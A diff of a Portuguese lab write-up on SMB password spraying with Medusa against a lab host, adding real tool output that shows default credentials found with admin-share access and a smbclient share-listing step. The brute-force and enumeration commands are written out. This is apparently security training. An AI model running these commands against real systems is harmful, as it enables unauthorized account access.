@@ -234,19 +234,23 @@ medusa -h 192.168.56.101 -U users_smb.txt -P pass1.txt -M smbnt -t 6
 medusa -h 192.168.56.101 -U users_smb.txt -P pass2.txt -M smbnt -t 6
 ```
 
-Quando uma combinação bate no SMB, o Medusa exibe a linha `ACCOUNT FOUND` indicando a conta e a senha válidas.
+Resultado obtido no Medusa:
+
+```text
+2026-12-19 20:43:54 ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+```
 
 ![Execução do password spraying SMB com Medusa](images/10-smb-spraying.png)
 
 #### Etapa D — Teste de privilégio com `smbclient`
 
-Com a conta retornada pelo Medusa, o passo final é listar os compartilhamentos disponíveis e testar se o usuário tem acesso a recursos restritos ou administrativos:
+Com a conta `msfadmin` retornada pelo Medusa (já indicando `ADMIN$ - Access Allowed` na saída da própria ferramenta), o passo seguinte é validar o acesso e listar os compartilhamentos disponíveis usando `smbclient`:
 
 ```bash
-smbclient -L //192.168.56.101 -U conta_encontrada
+smbclient -L //192.168.56.101 -U msfadmin
 ```
 
-Se a tentativa em um compartilhamento restrito retornar `NT_STATUS_ACCESS_DENIED`, a conta não tem privilégio para ele; se abrir o prompt `smb: \>`, o acesso administrativo ou a permissão indevida fica confirmada.
+A partir da lista retornada, dá para confirmar na prática quais recursos ficam acessíveis com essa credencial (prompt `smb: \>`) e quais retornam acesso negado (`NT_STATUS_ACCESS_DENIED`).
 
 ## Riscos e Mitigações
 
